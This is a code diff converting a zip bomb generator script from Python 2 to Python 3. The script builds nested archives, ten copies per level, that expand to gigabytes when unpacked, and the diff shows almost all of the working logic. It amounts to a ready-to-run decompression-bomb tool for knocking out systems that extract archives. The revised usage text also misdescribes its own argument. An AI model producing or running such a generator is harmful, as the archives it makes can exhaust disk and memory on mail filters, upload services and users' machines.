@@ -11,7 +11,7 @@ def get_file_size(filename):
 
 def generate_dummy_file(filename,size):
 	with open(filename,'w') as dummy:
-		for i in xrange(1024):
+		for i in range(1024):
 			dummy.write((size*1024*1024)*'0')
 
 def get_filename_without_extension(name):
@@ -27,7 +27,7 @@ def compress_file(infile,outfile):
 
 def make_copies_and_compress(infile, outfile, n_copies):
 	zf = zipfile.ZipFile(outfile, mode='w', allowZip64= True)
-	for i in xrange(n_copies):
+	for i in range(n_copies):
 		f_name = '%s-%d.%s' % (get_filename_without_extension(infile),i,get_extension(infile))
 		shutil.copy(infile,f_name)
 		zf.write(f_name, compress_type=zipfile.ZIP_DEFLATED)
@@ -36,8 +36,9 @@ def make_copies_and_compress(infile, outfile, n_copies):
 
 if __name__ == '__main__':
 	if len(sys.argv) < 3:
-		print 'Usage:\n'
-		print ' zipbomb.py n_levels out_zip_file'
+		print('Usage:')
+		print(' zipbomb.py size zip_file')
+		print(' (Size is multiplied by 10. For example, if size is 1, zip size is 10. If size is 2, zip size is 100.)')
 		exit()
 	n_levels = int(sys.argv[1])
 	out_zip_file = sys.argv[2]
@@ -48,7 +49,7 @@ if __name__ == '__main__':
 	compress_file(dummy_name, level_1_zip)
 	os.remove(dummy_name)
 	decompressed_size = 1
-	for i in xrange(1,n_levels+1):
+	for i in range(1,n_levels+1):
 		make_copies_and_compress('%d.zip'%i,'%d.zip'%(i+1),10)
 		decompressed_size *= 10
 		os.remove('%d.zip'%i)
@@ -56,6 +57,6 @@ if __name__ == '__main__':
 		os.remove(out_zip_file)
 	os.rename('%d.zip'%(n_levels+1),out_zip_file)
 	end_time = time.time()
-	print 'Compressed File Size: %.2f KB'%(get_file_size(out_zip_file)/1024.0)
-	print 'Size After Decompression: %d GB'%decompressed_size
-	print 'Generation Time: %.2fs'%(end_time - start_time)
+	print('Compressed File Size: %.2f KB'%(get_file_size(out_zip_file)/1024.0))
+	print('Size After Decompression: %d GB'%decompressed_size)
+	print('Generation Time: %.2fs'%(end_time - start_time))
